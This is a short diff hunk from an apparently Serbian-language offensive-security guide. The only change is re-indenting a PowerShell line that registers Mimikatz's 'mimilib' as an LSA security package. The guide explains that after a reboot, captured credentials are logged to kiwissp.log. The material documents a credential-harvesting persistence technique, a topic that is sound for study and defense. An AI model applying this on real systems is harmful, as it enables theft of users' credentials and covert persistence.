@@ -19,7 +19,7 @@ Tipična postojeća vrednost može da sadrži pakete kao što su `kerberos`, `ms
 Dodajte `mimilib` bez zamene postojećih paketa:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Nakon ponovnog pokretanja, paket se učitava u LSA, a naknadno uhvaćeni credentials se ovom implementacijom upisuju u `C:\Windows\System32\kiwissp.log`.<sup>[[2]](#references)[[3]](#references)</sup>
